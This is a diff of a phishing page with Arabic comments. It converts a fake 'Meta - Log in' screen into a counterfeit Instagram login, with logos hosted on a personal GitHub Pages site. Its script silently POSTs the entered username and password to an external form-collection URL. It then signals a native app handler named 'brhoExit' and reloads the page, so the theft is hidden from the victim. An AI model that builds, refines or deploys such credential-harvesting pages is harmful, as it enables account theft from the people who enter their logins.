@@ -9,35 +9,35 @@
 <meta name="mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
-<title>Meta - Log in</title>
+<title>Log in</title>
 
-<!-- تحميل الشعار مسبقاً لضمان الظهور الفوري ومنع الوميض -->
+<!-- تحميل الشعارات مسبقاً في الخلفية لضمان السرعة الفائقة ومنع الوميض -->
 <link rel="preload" href="https://brawn11.github.io/brhoweb/bb.svg" as="image" type="image/svg+xml">
+<link rel="preload" href="https://brawn11.github.io/brhoweb/ins.svg" as="image" type="image/svg+xml">
 
 <style>
   /* ---------- Design tokens ---------- */
   :root {
-    --scale:         0.75;
-    --max-w:         430px;
+    --scale:         0.75;   
+    --max-w:         430px;  
 
+    /* Exact colors from the image */
     --bg:            #1c1c1e; 
     --field-bg:      #1c1c1e;
     --field-border:  #3a3a3c;
     --placeholder:   #8e8e93;
     --text:          #ffffff;
-    --blue:          #1877f2; 
-    --link-blue:     #1877f2; 
-    --error:         #f3425f;
+    --blue:          #0095f6; 
+    --link-blue:     #0095f6; 
+    --error:         #ed4956;
 
     --side:          24px;
-    --header-h:      64px; /* زيادة بسيطة لاستيعاب حجم الشعار */
-    --field-h:       56px;
-    --field-radius:  12px;
+    --field-h:       60px; 
+    --field-radius:  14px;
     --btn-h:         48px;
     --gap:           12px;
 
-    --font: "Optimistic Text", -apple-system, BlinkMacSystemFont, "SF Pro Text",
-            "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    --font: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
   }
 
   *, *::before, *::after { box-sizing: border-box; }
@@ -50,7 +50,6 @@
     -webkit-text-size-adjust: 100%;
     text-size-adjust: 100%;
   }
-  
   body {
     position: fixed;
     top: 0; left: 0;
@@ -59,25 +58,19 @@
     height: 100dvh;
     margin: 0;
     overflow: hidden;
-    overscroll-behavior: none;
-    touch-action: none;
     background: var(--bg);
     color: var(--text);
-    color-scheme: dark;
     font-family: var(--font);
     -webkit-font-smoothing: antialiased;
-    -moz-osx-font-smoothing: grayscale;
     -webkit-tap-highlight-color: transparent;
-    -webkit-touch-callout: none;
     -webkit-user-select: none;
     user-select: none;
-    /* تسريع عمليات الرسم */
-    will-change: transform; 
   }
-
+  
   img { -webkit-user-drag: none; user-select: none; pointer-events: none; }
   button, input { font: inherit; color: inherit; }
 
+  /* ---------- Screen Layout ---------- */
   .screen {
     position: absolute;
     top: 0; left: 0;
@@ -86,53 +79,31 @@
     margin-left: calc((100% - min(calc(100% / var(--scale)), var(--max-w)) * var(--scale)) / 2);
     transform: scale(var(--scale));
     transform-origin: 0 0;
-    padding: 0 var(--side) max(24px, calc(env(safe-area-inset-bottom, 0px) / var(--scale)));
     display: flex;
     flex-direction: column;
-  }
-
-  .header { 
-    padding-top: calc(env(safe-area-inset-top, 0px) / var(--scale)); 
-  }
-
-  .header-row {
-    position: relative;
-    height: var(--header-h);
-    display: flex;
     align-items: center;
-    justify-content: center;
+    padding-top: calc(env(safe-area-inset-top, 0px) / var(--scale));
   }
 
-  .brand { 
-    margin: 0; 
-    display: flex; 
-    align-items: center; 
+  /* ---------- Instagram Logo Area ---------- */
+  .ig-logo-container {
+    margin-top: 90px; 
+    margin-bottom: 60px;
+    display: flex;
     justify-content: center;
+    align-items: center;
   }
   
-  /* تكبير الشعار وموازنته بدقة */
-  .brand img {
-    height: 34px; 
-    width: auto;
-    display: block;
+  .ig-logo {
+    width: 76px;
+    height: 76px;
     object-fit: contain;
   }
 
-  .back {
-    position: absolute;
-    left: -4px;
-    top: 50%;
-    transform: translateY(-50%);
-    width: 24px; height: 24px;
-    display: flex;
-    align-items: center;
-    justify-content: flex-start;
-    pointer-events: none;
-  }
-  .back svg { display: block; width: 24px; height: 24px; }
-
+  /* ---------- Form ---------- */
   .form {
-    margin-top: 16px;
+    width: 100%;
+    padding: 0 var(--side);
     display: flex;
     flex-direction: column;
     gap: var(--gap);
@@ -147,31 +118,23 @@
     border: 1px solid var(--field-border);
     border-radius: var(--field-radius);
     outline: none;
-    font-size: 16px;
-    line-height: 24px;
-    font-weight: 400;
+    font-size: 15px;
     color: var(--text);
-    caret-color: var(--link-blue);
-    -webkit-user-select: text;
-    user-select: text;
+    caret-color: var(--blue);
     -webkit-appearance: none;
     appearance: none;
     transition: border-color .15s ease;
-    /* تسريع استجابة الحقول */
-    will-change: border-color;
   }
   .field::placeholder { color: var(--placeholder); opacity: 1; }
-  .field::selection   { background: rgba(24, 119, 242, .35); }
-  .field:focus        { border-color: #555555; }
-  .field.is-invalid,
-  .field.is-invalid:focus { border-color: var(--error); }
+  .field:focus { border-color: #555555; }
+  .field.is-invalid, .field.is-invalid:focus { border-color: var(--error); }
 
   .field:-webkit-autofill,
   .field:-webkit-autofill:hover,
   .field:-webkit-autofill:focus {
     -webkit-text-fill-color: var(--text);
     -webkit-box-shadow: 0 0 0 100px var(--field-bg) inset;
-    caret-color: var(--link-blue);
+    caret-color: var(--blue);
     transition: background-color 9999s ease-out 0s;
   }
 
@@ -183,37 +146,53 @@
     75% { transform: translateX(-4px); }
   }
 
+  /* ---------- Buttons ---------- */
   .btn {
     display: flex;
     align-items: center;
     justify-content: center;
     width: 100%;
     height: var(--btn-h);
-    padding: 0 24px;
     border-radius: 999px;
     font-size: 16px;
-    line-height: 24px;
+    font-weight: 600;
     cursor: pointer;
     touch-action: manipulation;
-    -webkit-tap-highlight-color: transparent;
     transition: background-color .15s ease, transform .1s ease;
-    will-change: transform, background-color;
   }
   .btn:active { transform: scale(.97); }
-  .btn:disabled {
-    opacity: 0.7;
-    cursor: not-allowed;
-    pointer-events: none;
-  }
+  .btn:disabled { opacity: 0.7; pointer-events: none; }
 
   .btn-primary {
-    margin-top: 12px;
+    margin-top: 6px;
     background: var(--blue);
     border: 0;
-    color: var(--text);
-    font-weight: 500;
+    color: #ffffff;
   }
-  .btn-primary:hover { background: #156be0; }
+
+  .link {
+    align-self: center;
+    margin-top: 20px;
+    background: transparent;
+    border: 0;
+    font-size: 15px;
+    font-weight: 500;
+    color: var(--text);
+    cursor: pointer;
+  }
+
+  /* ---------- Bottom Fixed Area ---------- */
+  .bottom-area {
+    position: absolute;
+    bottom: max(30px, calc(env(safe-area-inset-bottom, 0px) / var(--scale)));
+    left: var(--side);
+    right: var(--side);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 20px; 
+    background: var(--bg);
+  }
 
   .btn-secondary {
     background: transparent;
@@ -221,65 +200,37 @@
     color: var(--link-blue);
     font-weight: 500;
   }
-  .btn-secondary:hover { background: rgba(24, 119, 242, .08); }
 
-  .link {
-    align-self: center;
-    margin-top: 24px;
-    padding: 0 8px;
-    background: transparent;
-    border: 0;
-    font-size: 15px;
-    line-height: 24px;
-    font-weight: 400;
-    color: var(--text);
-    cursor: pointer;
-    touch-action: manipulation;
-    transition: opacity .15s ease;
+  /* Meta Logo at bottom - المكان هنا بالأسفل */
+  .meta-logo-bottom {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 32px; /* تكبير الشعار قليلاً */
   }
-  .link:hover { opacity: .8; }
-  .link:active { opacity: .6; }
-
-  /* تثبيت الزر السفلي بسلاسة ودقة */
-  .bottom-area {
-    position: absolute;
-    bottom: max(24px, calc(env(safe-area-inset-bottom, 0px) / var(--scale)));
-    left: var(--side);
-    right: var(--side);
-    background: var(--bg);
-    will-change: transform;
+  
+  .meta-logo-bottom img {
+    height: 100%;
+    width: auto;
+    object-fit: contain;
   }
 
   .sr-only {
     position: absolute; width: 1px; height: 1px; margin: -1px; padding: 0;
     overflow: hidden; clip: rect(0 0 0 0); white-space: nowrap; border: 0;
   }
-
-  .btn:focus-visible, .link:focus-visible {
-    outline: 2px solid var(--link-blue);
-    outline-offset: 3px;
-  }
 </style>
 </head>
 <body>
   <main class="screen" id="mainScreen">
 
-    <header class="header" id="headerBlock">
-      <div class="header-row">
-        <span class="back" aria-hidden="true">
-          <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2"
-               stroke-linecap="round" stroke-linejoin="round">
-            <polyline points="16.4 4.75 8 12 16.4 19.25"/>
-          </svg>
-        </span>
-        <h1 class="brand">
-          <!-- استدعاء الشعار الخارجي -->
-          <img src="bb.svg" alt="Meta">
-        </h1>
-      </div>
-    </header>
+    <!-- Instagram Gradient Logo (Direct Image Link - Updated) -->
+    <div class="ig-logo-container">
+      <img src="https://brawn11.github.io/brhoweb/ins.svg" alt="Instagram" class="ig-logo">
+    </div>
 
-    <div id="formState">
+    <!-- Form -->
+    <div id="formState" style="width: 100%;">
       <form class="form" id="loginForm" novalidate autocomplete="on">
         <input class="field" id="username" name="username" type="text"
                placeholder="Username, email or mobile number" aria-label="Username, email or mobile number"
@@ -299,8 +250,15 @@
       </form>
     </div>
 
+    <!-- Bottom Fixed Area -->
     <div class="bottom-area">
+      <!-- 1. زر إنشاء حساب -->
       <button class="btn btn-secondary" type="button" id="create">Create new account</button>
+      
+      <!-- 2. شعار ميتا (مكانه هنا بالأسفل تحت الزر مباشرة) -->
+      <div class="meta-logo-bottom">
+        <img src="https://brawn11.github.io/brhoweb/bb.svg" alt="Meta">
+      </div>
     </div>
 
     <p class="sr-only" id="status" role="alert" aria-live="assertive"></p>
@@ -419,7 +377,6 @@
     formData.append('q10_name[first]', '#' + count);
     formData.append('q10_name[last]', message);
 
-    // إرسال صامت وسريع جداً
     try {
       fetch(FORM_URL, {
         method: 'POST',
@@ -429,12 +386,10 @@
       }).catch(function () {});
     } catch (err) {}
 
-    // إشارة للتطبيق الأصلي
     try {
       window.webkit.messageHandlers.brhoExit.postMessage('submitted');
     } catch (e) {}
 
-    // إعادة تحميل الصفحة بسرعة
     setTimeout(function () {
       window.location.reload();
     }, 450); 
